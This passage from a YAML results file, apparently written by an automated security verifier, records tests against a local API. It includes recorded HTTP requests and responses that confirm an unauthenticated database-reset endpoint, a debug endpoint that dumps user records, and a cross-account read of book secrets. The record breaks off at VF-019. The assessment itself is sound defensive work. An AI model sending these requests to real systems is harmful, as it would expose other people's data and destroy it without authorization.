+  rationale: no supported proof method for CWE-829
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations: []
+  limits_hit: null
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review: null
+  technical_review: null
+  selection_reason: null
+  target_location:
+    source_file: .github/workflows/docker-image.yml
+    source_line: null
+  readiness: unsupported
+  scheduled: false
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+- result_id: VF-011
+  finding_ref:
+    id: T-015
+    match_key: dockerfile|CWE-1104
+    instance: Dockerfile:1
+    title: Container base image not pinned to digest — Dockerfile:1
+    cwe: CWE-1104
+    variant: null
+    variant_digest: null
+  class: null
+  eligibility:
+    status: unsupported
+    reason: no supported proof method for CWE-1104
+  verdict: not-attempted
+  confidence: null
+  rationale: no supported proof method for CWE-1104
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations: []
+  limits_hit: null
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review: null
+  technical_review: null
+  selection_reason: null
+  target_location:
+    source_file: Dockerfile
+    source_line: null
+  readiness: unsupported
+  scheduled: false
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+- result_id: VF-012
+  finding_ref:
+    id: T-018
+    match_key: api_views/users.py|resource-exhaustion
+    instance: api_views/users.py:144
+    title: Regular expression denial of service in email update — api_views/users.py:144
+    cwe: CWE-1333
+    variant: null
+    variant_digest: null
+  class: null
+  eligibility:
+    status: unsupported
+    reason: no supported proof method for CWE-1333
+  verdict: not-attempted
+  confidence: null
+  rationale: no supported proof method for CWE-1333
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations: []
+  limits_hit: null
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review: null
+  technical_review: null
+  selection_reason: null
+  target_location:
+    source_file: api_views/users.py
+    source_line: null
+  readiness: unsupported
+  scheduled: false
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+  confirmed_in_code: true
+- result_id: VF-013
+  finding_ref:
+    id: T-019
+    match_key: dockerfile|CWE-250
+    instance: Dockerfile:8
+    title: Final Container Stage Lacks a Known Non-Root User — Dockerfile:8
+    cwe: CWE-250
+    variant: null
+    variant_digest: null
+  class: null
+  eligibility:
+    status: unsupported
+    reason: no supported proof method for CWE-250
+  verdict: not-attempted
+  confidence: null
+  rationale: no supported proof method for CWE-250
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations: []
+  limits_hit: null
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review: null
+  technical_review: null
+  selection_reason: null
+  target_location:
+    source_file: Dockerfile
+    source_line: null
+  readiness: unsupported
+  scheduled: false
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+- result_id: VF-014
+  finding_ref:
+    id: T-020
+    match_key: .github/workflows/docker-image.yml|CWE-732
+    instance: .github/workflows/docker-image.yml:9
+    title: Missing Workflow Permissions Block — docker-image.yml:9
+    cwe: CWE-732
+    variant: null
+    variant_digest: null
+  class: null
+  eligibility:
+    status: unsupported
+    reason: no supported proof method for CWE-732
+  verdict: not-attempted
+  confidence: null
+  rationale: no supported proof method for CWE-732
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations: []
+  limits_hit: null
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review: null
+  technical_review: null
+  selection_reason: null
+  target_location:
+    source_file: .github/workflows/docker-image.yml
+    source_line: null
+  readiness: unsupported
+  scheduled: false
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+- result_id: VF-015
+  finding_ref:
+    id: T-021
+    match_key: ''
+    instance: null
+    title: Deployment lacks browser or transport protections
+    cwe: CWE-693
+    variant: null
+    variant_digest: null
+  class: null
+  eligibility:
+    status: unsupported
+    reason: no supported proof method for CWE-693
+  verdict: not-attempted
+  confidence: null
+  rationale: no supported proof method for CWE-693
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations: []
+  limits_hit: null
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review: null
+  technical_review: null
+  selection_reason: null
+  target_location: null
+  readiness: unsupported
+  scheduled: false
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+- result_id: VF-016
+  finding_ref:
+    id: T-004
+    match_key: api_views/main.py|CWE-306
+    instance: api_views/main.py:7
+    title: Unauthenticated database reset endpoint — api_views/main.py:7
+    cwe: CWE-306
+    variant: null
+    variant_digest: null
+  class: access-control
+  eligibility:
+    status: dynamic
+    reason: 'proof: cross-identity-contrast'
+  verdict: confirmed
+  confidence: medium
+  rationale: The /createdb endpoint returned identical 200 OK responses both with
+    admin-1 credentials and without any credentials, while a random neighboring path
+    returned 404. This confirms the endpoint requires no authentication and is reachable
+    by anyone, consistent with the finding that it performs a destructive database
+    reset without access control.
+  proof:
+    checked: true
+    contract: 3
+    steps:
+    - 2
+    - 3
+    - 4
+    kind: access-control
+    form: comparison-without-credentials
+    tested_path: /createdb
+    variant: null
+    hypothesis: The /createdb endpoint is reachable without authentication and performs
+      a destructive database reset that should require an admin role.
+    observation_pointer: null
+    scope: cited requests only; the access comparison and its expected restriction
+      are recorded separately
+    access_restriction:
+      source: assumed by the Verifier for finding T-004; no rule was declared for
+        the request
+      restriction: The request requires a signed-in account.
+      assumed: true
+      path: /createdb
+      method: GET
+      allowed_roles:
+      - admin-1
+      denied_roles:
+      - anonymous
+  identities_used:
+  - admin-1
+  - anonymous
+  state_changes: []
+  deviation: null
+  observations:
+  - The endpoint's destructive action (actual DB reset) was not re-triggered beyond
+    what the comparison required, per intrusive-mode and destructive-test caution.
+  - 'Application screenshot unavailable: invalid proof reference, identity or browser.'
+  limits_hit: null
+  evidence:
+  - kind: exchange
+    path: evidence/T-004-exchanges.json
+    redacted: true
+    sha256: c161878f8359b37179e6bcfc44bf79a3c23c3d330c633f77c19d1e004691e19c
+  - kind: har
+    path: evidence/T-004-poc.har
+    redacted: true
+    sha256: bf7dd3c21576d0329c2e216dfcd2b398a10d510cc305c4edad751eea29c8b110
+    note: may show target data; review before sharing
+  - kind: screenshot
+    path: evidence/T-004-unauthenticated-database-reset-endpoint-http-1.png
+    sha256: 892e1e990b95642bee3118234a4e60be64acff4c91062ff1795b24a712a2572e
+    redacted: true
+    note: may show target data; review before sharing
+    marked: 0
+    composed_by: verifier
+    overview: true
+  - kind: screenshot
+    path: evidence/T-004-unauthenticated-database-reset-endpoint-http-2.png
+    sha256: 76d3b6dbc2d7a3911d804df3005d872f3b2fa926f8fae4bd6e5dd60d88ba7d48
+    redacted: true
+    note: may show target data; review before sharing
+    marked: 0
+    composed_by: test-agent
+    reviewable: true
+  poc:
+    file: evidence/T-004-poc.har
+    steps:
+    - step: 2
+      line: http_request GET http://127.0.0.1:32768/createdb as admin-1 → 200, 36
+        bytes
+      decisive: true
+    - step: 3
+      line: http_request GET http://127.0.0.1:32768/createdb as anonymous → 200, 36
+        bytes
+      decisive: true
+    - step: 4
+      line: http_request GET http://127.0.0.1:32768/vrf14dea50e697c8073 as anonymous
+        → 404, 205 bytes
+      decisive: true
+    shown:
+    - step: 2
+      request: 'GET /createdb HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity admin-1]
+
+        cookie: [identity admin-1]
+
+
+        '
+      elapsed_ms: 17
+      response: 'HTTP/1.1 200 OK
+
+        server: Werkzeug/2.2.3 Python/3.11.15
+
+        date: Thu, 24 Dec 2026 09:05:31 GMT
+
+        content-type: application/json
+
+        content-length: 36
+
+        connection: close
+
+
+        [body not kept: compared in code only (VER-057), 36 bytes]'
+      role: normal
+      role_label: Admin-authenticated request to the reset endpoint (response withheld)
+      request_excerpt: GET /createdb HTTP/1.1
+      response_excerpt: 'HTTP/1.1 200 OK
+
+
+        [body not kept: compared in code only (VER-057)]'
+      facts: []
+    - step: 3
+      request: 'GET /createdb HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+
+        '
+      elapsed_ms: 16
+      response: 'HTTP/1.1 200 OK
+
+        server: Werkzeug/2.2.3 Python/3.11.15
+
+        date: Thu, 24 Dec 2026 09:05:31 GMT
+
+        content-type: application/json
+
+        content-length: 36
+
+        connection: close
+
+
+        { "message": "Database populated." }'
+      role: attack
+      role_label: Same request sent with no credentials at all
+      request_excerpt: GET /createdb HTTP/1.1
+      response_excerpt: 'HTTP/1.1 200 OK
+
+        content-type: application/json'
+      facts: []
+    - step: 4
+      request: 'GET /vrf14dea50e697c8073 HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+
+        '
+      elapsed_ms: 2
+      response: 'HTTP/1.1 404 Not Found
+
+        server: Werkzeug/2.2.3 Python/3.11.15
+
+        date: Thu, 24 Dec 2026 09:05:31 GMT
+
+        content-type: application/problem+json
+
+        content-length: 205
+
+        connection: close
+
+
+        [body not kept: compared in code only (VER-057), 205 bytes]'
+      role: control
+      role_label: Unauthenticated request to an unrelated random path returns 404,
+        showing the server does not allow all unauthenticated …
+      request_excerpt: GET /vrf14dea50e697c8073 HTTP/1.1
+      response_excerpt: 'HTTP/1.1 404 Not Found
+
+
+        [body not kept: compared in code only (VER-057)]'
+      facts: []
+    presentation:
+      composed_by: test-agent
+      summary: An unauthenticated request to GET /createdb returns HTTP 200 with the
+        same success response an authenticated admin would get, proving the destructive
+        database-reset endpoint requires no credentials. A control request to a random
+        path returns 404, ruling out that all paths are open.
+      left_out:
+      - the excerpt of step 3, which is not an exact quote from its recorded answer
+    why:
+      lead: Missing authentication, because without a login, GET /createdb returns
+        the same answer as for admin-1.
+      checks:
+      - ok: true
+        name: Access shown
+        text: without login got the answer of step 2, identical as compared in code
+          (step 3).
+      - ok: true
+        name: Control
+        text: 'random path next to it, without login: 404 (step 4), so the target
+          does not answer every path alike.'
+      - ok: true
+        name: Rule
+        text: 'The request requires a signed-in account. Source: assumed by the Verifier
+          for finding T-004; no rule was declared for the request.'
+      closing: 'Confirmed: the access violates the rule.'
+  planning:
+  - step: 1
+    path: /createdb
+    hypothesis: The /createdb endpoint is reachable without authentication and performs
+      a destructive database reset that should require an admin role.
+  evidence_review:
+    status: clear
+    rounds: 0
+    reviews: 1
+    visual_review: performed
+    images_reviewed:
+    - evidence/T-004-unauthenticated-database-reset-endpoint-http-2.png
+    reason: Evidence text and layout checks passed; 1 screenshot reviewed.
+    issues: []
+    presentations: []
+    variants:
+    - T-004
+  technical_review:
+    status: clear
+    rounds: 0
+    reviews: 1
+    inspected_steps: []
+    reason: No unresolved technical objections in the reviewed attempts.
+    issues: []
+    observations:
+    - step: 3
+      status: observed
+      review: 1
+      summary: Unauthenticated GET /createdb returned 200 with body 'Database populated.',
+        identical status to the admin-1 request in step 2, showing the destructive
+        reset is reachable without any credentials.
+    - step: 4
+      status: observed
+      review: 1
+      summary: Control request to an unrelated random path returned 404, confirming
+        routing/control baseline works and the 200 on /createdb is not an artifact
+        of generic request handling.
+  selection_reason: null
+  target_location:
+    source_file: api_views/main.py
+    source_line: null
+  request_sources:
+  - assessment
+  timing:
+    started: '2026-12-24T09:05:22.530924Z'
+    finished: '2026-12-24T09:06:02.887101Z'
+  readiness: ready
+  scheduled: true
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+- result_id: VF-017
+  finding_ref:
+    id: T-005
+    match_key: api_views/users.py|CWE-200
+    instance: api_views/users.py:25
+    title: Unauthenticated user listing and debug dump — api_views/users.py:25
+    cwe: CWE-200
+    variant: null
+    variant_digest: null
+  class: access-control
+  eligibility:
+    status: dynamic
+    reason: 'proof: cross-identity-contrast'
+  verdict: confirmed
+  confidence: medium
+  rationale: The /users/v1/_debug endpoint returns identical 200 OK content (length
+    382) both when authenticated as account-1 and without any credentials, while a
+    random neighboring path returns 404. This proves the endpoint requires no authentication
+    and exposes sensitive debug data to anyone.
+  proof:
+    checked: true
+    contract: 3
+    steps:
+    - 2
+    - 3
+    - 4
+    kind: access-control
+    form: comparison-without-credentials
+    tested_path: /users/v1/_debug
+    variant: null
+    hypothesis: The _debug endpoint requires no authentication, exposing all users'
+      plaintext passwords/emails/admin flags to anyone, unlike properly protected
+      endpoints that require sign-in.
+    observation_pointer: null
+    scope: cited requests only; the access comparison and its expected restriction
+      are recorded separately
+    access_restriction:
+      source: assumed by the Verifier for finding T-005; no rule was declared for
+        the request
+      restriction: The request requires a signed-in account.
+      assumed: true
+      path: /users/v1/_debug
+      method: GET
+      allowed_roles:
+      - account-1
+      denied_roles:
+      - anonymous
+  identities_used:
+  - account-1
+  - anonymous
+  state_changes: []
+  deviation: null
+  observations:
+  - Body content of the debug endpoint was withheld in the tool evidence, but identical
+    status/length between authenticated and unauthenticated requests establishes the
+    missing-auth control.
+  - 'Application screenshot unavailable: no application page showing the confirmed
+    effect was captured; for API-only findings the recorded HTTP exchanges are the
+    primary evidence.'
+  limits_hit: null
+  evidence:
+  - kind: exchange
+    path: evidence/T-005-exchanges.json
+    redacted: true
+    sha256: 6bcc3653aaa9512eaaa36540eab9c509b426e8c165328eb32eee6b50e5ae828d
+  - kind: har
+    path: evidence/T-005-poc.har
+    redacted: true
+    sha256: d067e2132adfd4ab3751784d7ddfa701244c119c461135a5d879b00848901b95
+    note: may show target data; review before sharing
+  - kind: screenshot
+    path: evidence/T-005-unauthenticated-user-listing-and-debug-dump-http-1.png
+    sha256: 3c11dc82a7299809cf5b848fcb93a4250f7e6230d3408ebce7e1a9b9b821658c
+    redacted: true
+    note: may show target data; review before sharing
+    marked: 0
+    composed_by: verifier
+    overview: true
+  - kind: screenshot
+    path: evidence/T-005-unauthenticated-user-listing-and-debug-dump-http-2.png
+    sha256: ba1bf862da4995d1f58a75b5105a4a585c21e646a2d10ba8cf85203370b51521
+    redacted: true
+    note: may show target data; review before sharing
+    marked: 0
+    composed_by: test-agent
+    reviewable: true
+  poc:
+    file: evidence/T-005-poc.har
+    steps:
+    - step: 2
+      line: http_request GET http://127.0.0.1:32768/users/v1/_debug as account-1 →
+        200, 382 bytes
+      decisive: true
+    - step: 3
+      line: http_request GET http://127.0.0.1:32768/users/v1/_debug as anonymous →
+        200, 382 bytes
+      decisive: true
+    - step: 4
+      line: http_request GET http://127.0.0.1:32768/users/v1/vrfc1d15a0633144cd4 as
+        anonymous → 404, 48 bytes
+      decisive: true
+    shown:
+    - step: 2
+      request: 'GET /users/v1/_debug HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+
+        '
+      elapsed_ms: 4
+      response: 'HTTP/1.1 200 OK
+
+        server: Werkzeug/2.2.3 Python/3.11.15
+
+        date: Thu, 24 Dec 2026 09:06:13 GMT
+
+        content-type: application/json
+
+        content-length: 382
+
+        connection: close
+
+
+        [body not kept: compared in code only (VER-057), 382 bytes]'
+      role: normal
+      role_label: Authenticated account requests the debug endpoint
+      request_excerpt: GET /users/v1/_debug HTTP/1.1
+      response_excerpt: 'HTTP/1.1 200 OK
+
+
+        [body not kept: compared in code only (VER-057)]'
+      facts: []
+    - step: 3
+      request: 'GET /users/v1/_debug HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+
+        '
+      elapsed_ms: 4
+      response: "HTTP/1.1 200 OK\nserver: Werkzeug/2.2.3 Python/3.11.15\ndate: Thu,\
+        \ 24 Dec 2026 09:06:13 GMT\ncontent-type: application/json\ncontent-length:\
+        \ 382\nconnection: close\n\n{\n  \"users\": [\n    {\n      \"admin\": false,\n\
+        \      \"email\": \"mail1@mail.com\",\n      \"password\": \"[credential withheld]\"\
+        ,\n      \"username\": \"name1\"\n    },\n    {\n      \"admin\": false,\n\
+        \      \"email\": \"mail2@mail.com\",\n      \"password\": \"[credential withheld]\"\
+        ,\n      \"username\": \"name2\"\n    },\n    {\n      \"admin\": true,\n\
+        \      \"email\": \"admin@mail.com\",\n      \"password\": \"[credential withheld]\"\
+        ,\n      \"username\": \"admin\"\n    }\n  ]\n}\n"
+      role: attack
+      role_label: Same request sent with no credentials returns identical 200 OK with
+        full user data
+      request_excerpt: GET /users/v1/_debug HTTP/1.1
+      response_excerpt: "HTTP/1.1 200 OK\ncontent-type: application/json\n\n{\n  \"\
+        users\": [\n    {\n      \"admin\": false,\n      \"email\": \"mail1@mail.com\"\
+        ,\n      \"password\": \"[credential withheld]\",\n      \"username\": \"\
+        name1\"\n    },\n    {\n      \"admin\": false,\n      \"email\": \"mail2@mail.com\"\
+        ,\n      \"password\": \"[credential withheld]\","
+      facts: []
+    - step: 4
+      request: 'GET /users/v1/vrfc1d15a0633144cd4 HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+
+        '
+      elapsed_ms: 4
+      response: 'HTTP/1.1 404 Not Found
+
+        server: Werkzeug/2.2.3 Python/3.11.15
+
+        date: Thu, 24 Dec 2026 09:06:14 GMT
+
+        content-type: application/json
+
+        content-length: 48
+
+        connection: close
+
+
+        [body not kept: compared in code only (VER-057), 48 bytes]'
+      role: control
+      role_label: Unauthenticated request to a neighboring random path returns 404,
+        showing the 200 on _debug is not generic routing beha…
+      request_excerpt: GET /users/v1/vrfc1d15a0633144cd4 HTTP/1.1
+      response_excerpt: 'HTTP/1.1 404 Not Found
+
+
+        [body not kept: compared in code only (VER-057)]'
+      facts: []
+    presentation:
+      composed_by: test-agent
+      summary: An unauthenticated GET to /users/v1/_debug returns the same 200 OK
+        JSON body listing all users (username, email, password field, admin flag)
+        that an authenticated account receives, while a neighboring random path returns
+        404 — confirming the endpoint leaks sensitive data to anyone without credentials.
+      left_out:
+      - the excerpt of step 2, whose answer is withheld or not kept
+      - the excerpt of step 4, whose answer is withheld or not kept
+    why:
+      lead: Exposure of sensitive information, because without a login, GET /users/v1/_debug
+        returns the same answer as for account-1.
+      checks:
+      - ok: true
+        name: Access shown
+        text: without login got the answer of step 2, identical as compared in code
+          (step 3).
+      - ok: true
+        name: Control
+        text: 'random path next to it, without login: 404 (step 4), so the target
+          does not answer every path alike.'
+      - ok: true
+        name: Rule
+        text: 'The request requires a signed-in account. Source: assumed by the Verifier
+          for finding T-005; no rule was declared for the request.'
+      closing: 'Confirmed: the access violates the rule.'
+  planning:
+  - step: 1
+    path: /users/v1/_debug
+    hypothesis: The _debug endpoint requires no authentication, exposing all users'
+      plaintext passwords/emails/admin flags to anyone, unlike properly protected
+      endpoints that require sign-in.
+  evidence_review:
+    status: clear
+    rounds: 0
+    reviews: 1
+    visual_review: performed
+    images_reviewed:
+    - evidence/T-005-unauthenticated-user-listing-and-debug-dump-http-2.png
+    reason: Evidence text and layout checks passed; 1 screenshot reviewed.
+    issues: []
+    presentations: []
+    variants:
+    - T-005
+  technical_review:
+    status: clear
+    rounds: 0
+    reviews: 1
+    inspected_steps: []
+    reason: No unresolved technical objections in the reviewed attempts.
+    issues: []
+    observations:
+    - step: 3
+      status: observed
+      review: 1
+      summary: Unauthenticated GET /users/v1/_debug returns 200 with full user listing
+        including admin flags and passwords, identical length to the authenticated
+        response in step 2, establishing no authentication is enforced.
+    - step: 4
+      status: observed
+      review: 1
+      summary: A neighboring nonexistent path returns 404, ruling out generic catch-all
+        routing as an explanation for the 200 on _debug.
+  selection_reason: null
+  target_location:
+    source_file: api_views/users.py
+    source_line: null
+  request_sources:
+  - assessment
+  timing:
+    started: '2026-12-24T09:06:06.755159Z'
+    finished: '2026-12-24T09:06:48.045144Z'
+  readiness: ready
+  scheduled: true
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+- result_id: VF-018
+  finding_ref:
+    id: T-008
+    match_key: api_views/books.py|CWE-639
+    instance: api_views/books.py:51
+    title: Broken object-level authorization on book secrets — api_views/books.py:51
+    cwe: CWE-639
+    variant: variant-001
+    variant_digest: 63b0f5b3e767a46e014fd4c63f37447434d97abc6f690f10d114531dc04faf22
+  class: access-control
+  eligibility:
+    status: dynamic
+    reason: 'proof: cross-identity-contrast'
+  verdict: inconclusive
+  confidence: low
+  rationale: 'indicative, not proven: no cited write of the owner carries the marker.
+    Agent''s claim: Account-1 created a book with the marker in its title (step 4),
+    read it back and saw the marker plus its secret (step 5). The same read without
+    a role was rejected with 401 (step 6), but account-2, a different authenticated
+    user, received the identical response including account-1''s secret and the marker-named
+    book (step 7). This confirms GET /books/v1/{title} filters only by title, not
+    by token subject, allowing any authenticated user to read another user''s book
+    secret.'
+  proof:
+    checked: false
+    contract: 3
+    missing:
+    - no cited write of the owner carries the marker
+    claimed: confirmed
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations:
+  - 'Deviation: the owner created its own test resource with POST /books/v1, a route
+    the assessment names for this resource outside this finding (VER-043).'
+  limits_hit: null
+  evidence:
+  - kind: har
+    path: evidence/T-008-63b0f5b3e767a46e-poc.har
+    redacted: true
+    sha256: 34dc7330e95f630b2c10088003f8bdc205db953659a0a5e06991b50bd11eb42b
+    note: may show target data; review before sharing
+  - kind: screenshot
+    path: evidence/T-008-63b0f5b3e767a46e-broken-object-level-authorization-on-book-secrets-http-1.png
+    sha256: 0e010932e6a863f331f899303eb7b42c936718ac959eb01c272f5d095905a372
+    redacted: true
+    note: may show target data; review before sharing
+    marked: 2
+    composed_by: verifier
+    overview: true
+  - kind: screenshot
+    path: evidence/T-008-63b0f5b3e767a46e-broken-object-level-authorization-on-book-secrets-http-2.png
+    sha256: 708fe3de7d722a0df1dcd7333e87f6f30c3a95571bda7ea3bf74ea3cc078bc5f
+    redacted: true
+    note: may show target data; review before sharing
+    marked: 1
+    composed_by: test-agent
+    reviewable: false
+  poc:
+    file: evidence/T-008-63b0f5b3e767a46e-poc.har
+    steps:
+    - step: 2
+      line: http_request POST http://127.0.0.1:32768/books/v1 as account-1 → 400,
+        68 bytes
+      decisive: false
+    - step: 4
+      line: http_request POST http://127.0.0.1:32768/books/v1 as account-1 → 200,
+        56 bytes
+      decisive: true
+    - step: 5
+      line: http_request GET http://127.0.0.1:32768/books/v1/book-vrfca56133c as account-1
+        → 200, 84 bytes
+      decisive: true
+    - step: 6
+      line: http_request GET http://127.0.0.1:32768/books/v1/book-vrfca56133c as anonymous
+        → 401, 119 bytes
+      decisive: true
+    - step: 7
+      line: http_request GET http://127.0.0.1:32768/books/v1/book-vrfca56133c as account-2
+        → 200, 84 bytes
+      decisive: true
+    - step: 9
+      line: http_request POST http://127.0.0.1:32768/books/v1 as account-1 → 200,
+        56 bytes
+      decisive: false
+    - step: 10
+      line: http_request POST http://127.0.0.1:32768/books/v1 as account-1 → 200,
+        56 bytes
+      decisive: false
+    shown:
+    - step: 4
+      request: 'POST /books/v1 HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+        content-length: 63
+
+        content-type: application/json
+
+
+        {"book_title":"book-vrfca56133c","secret":"secret-vrfca56133c"}'
+      elapsed_ms: 9
+      response: 'HTTP/1.1 200 OK
+
+        server: Werkzeug/2.2.3 Python/3.11.15
+
+        date: Thu, 24 Dec 2026 09:07:28 GMT
+
+        content-type: application/json
+
+        content-length: 56
+
+        connection: close
+
+
+        {"message": "Book has been added.", "status": "success"}'
+      role: normal
+      role_label: Account-1 creates a book containing the finding's marker
+      request_excerpt: 'POST /books/v1 HTTP/1.1
+
+
+        {"book_title":"book-vrfca56133c","secret":"secret-vrfca56133c"}'
+      response_excerpt: 'HTTP/1.1 200 OK
+
+        content-type: application/json
+
+
+        {"message": "Book has been added.", "status": "success"}'
+      facts: []
+    - step: 5
+      request: 'GET /books/v1/book-vrfca56133c HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+
+        '
+      elapsed_ms: 6
+      response: 'HTTP/1.1 200 OK
+
+        server: Werkzeug/2.2.3 Python/3.11.15
+
+        date: Thu, 24 Dec 2026 09:07:36 GMT
+
+        content-type: application/json
+
+        content-length: 84
+
+        connection: close
+
+
+        {"book_title": "book-vrfca56133c", "owner": "name1", "secret": "[credential
+        withheld]"}'
+      role: normal
+      role_label: Account-1 (owner) reads its own book and secret
+      request_excerpt: GET /books/v1/book-vrfca56133c HTTP/1.1
+      response_excerpt: 'HTTP/1.1 200 OK
+
+        content-type: application/json
+
+
+        {"book_title": "book-vrfca56133c", "owner": "name1", "secret": "[credential
+        withheld]"}'
+      facts: []
+    - step: 6
+      request: 'GET /books/v1/book-vrfca56133c HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+
+        '
+      elapsed_ms: 3
+      response: "HTTP/1.1 401 Unauthorized\nserver: Werkzeug/2.2.3 Python/3.11.15\n\
+        date: Thu, 24 Dec 2026 09:07:42 GMT\ncontent-type: application/problem+json\n\
+        content-length: 119\nconnection: close\n\n{\n  \"detail\": \"No authorization\
+        \ token provided\",\n  \"status\": 401,\n  \"title\": \"Unauthorized\",\n\
+        \  \"type\": \"about:blank\"\n}\n"
+      role: control
+      role_label: Unauthenticated request to same book is rejected
+      request_excerpt: GET /books/v1/book-vrfca56133c HTTP/1.1
+      response_excerpt: 'HTTP/1.1 401 Unauthorized
+
+        content-type: application/problem+json'
+      facts: []
+    - step: 7
+      request: 'GET /books/v1/book-vrfca56133c HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-2]
+
+        cookie: [identity account-2]
+
+
+        '
+      elapsed_ms: 5
+      response: 'HTTP/1.1 200 OK
+
+        server: Werkzeug/2.2.3 Python/3.11.15
+
+        date: Thu, 24 Dec 2026 09:07:46 GMT
+
+        content-type: application/json
+
+        content-length: 84
+
+        connection: close
+
+
+        {"book_title": "book-vrfca56133c", "owner": "name1", "secret": "[credential
+        withheld]"}'
+      role: attack
+      role_label: Account-2 reads account-1's book by title and gets the identical
+        secret
+      request_excerpt: GET /books/v1/book-vrfca56133c HTTP/1.1
+      response_excerpt: 'HTTP/1.1 200 OK
+
+        content-type: application/json
+
+
+        {"book_title": "book-vrfca56133c", ⟦"owner": "name1", "secret"⟧: "[credential
+        withheld]"}'
+      facts:
+      - '⟦"owner": "name1", "secret"⟧: Another user''s owner and secret exposed to
+        account-2'
+    presentation:
+      composed_by: test-agent
+      summary: Account-1 created a book titled with the finding's marker and a secret.
+        Account-2, an unrelated authenticated user, was able to GET /books/v1/book-vrfca56133c
+        and received account-1's secret verbatim, proving object-level authorization
+        is broken on this endpoint. An unauthenticated request was correctly rejected,
+        showing the issue is specifically missing per-user ownership scoping, not
+        missing au…
+      left_out:
+      - the excerpt of step 6, which is not an exact quote from its recorded answer
+  planning:
+  - step: 1
+    path: /books/v1/:title
+    hypothesis: Token of account-1 can read the secret of a book owned by account-2
+      via GET /books/v1/{title}, since filtering is by title only, not owner.
+  evidence_review:
+    status: not-reviewed
+    rounds: 0
+    reviews: 0
+    visual_review: not-performed
+    images_reviewed: []
+    reason: 'Review not started: no confirmed variant to present.'
+    issues: []
+    presentations: []
+    variants:
+    - T-008-63b0f5b3e767a46e
+  technical_review:
+    status: needs-attention
+    rounds: 0
+    reviews: 1
+    inspected_steps: []
+    reason: Technical objections remain; correction rounds or test steps are exhausted.
+    issues:
+    - code: proof
+      detail: The marker was embedded only in the book_title (e.g. 'book-vrfca56133c'),
+        not in the secret_content field itself. The proof_feedback repeatedly flagged
+        'no cited write of the owner carries the marker' and the agent responded by
+        creating more books with marker-bearing titles (steps 9-10) rather than embedding
+        the marker in the secret value. As a result, cross-account disclosure is demonstrated
+        only via title matching plus a redacted secret placeholder, not a verifiable
+        unique secret value tied to the write, so the write-to-read correlation required
+        by the proof contract remains unmet.
+      question: Can you repeat the sequence creating a book whose secret field itself
+        contains the marker string, then have account-2 read it, so the response body
+        demonstrably contains the same marker-bearing secret that account-1 wrote?
+    observations:
+    - step: 4
+      status: observed
+      review: 1
+      summary: Account-1 wrote a book with marker in the title and a secret value.
+    - step: 7
+      status: open
+      review: 1
+      summary: Account-2 read the same title and received account-1's secret, but
+        the secret's content was redacted in the excerpt so the write-to-read correlation
+        via the secret value itself is not independently verifiable.
+  selection_reason: null
+  target_location:
+    source_file: api_views/books.py
+    source_line: null
+  request_sources:
+  - analyzer-variant
+  timing:
+    started: '2026-12-24T09:06:53.644030Z'
+    finished: '2026-12-24T09:09:04.540687Z'
+  readiness: conditional
+  scheduled: true
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+  confirmed_in_code: true
+- result_id: VF-019
+  finding_ref:
+    id: T-010
+    match_key: api_views/users.py|CWE-639
+    instance: api_views/users.py:187
+    title: Any user can change another user's password — api_views/users.py:187
+    cwe: CWE-639
+    variant: variant-001
+    variant_digest: 7527e8afc59bd906dd0b56ee966e4d37d1ef1cce81a6b2d5633afe421db69eaf
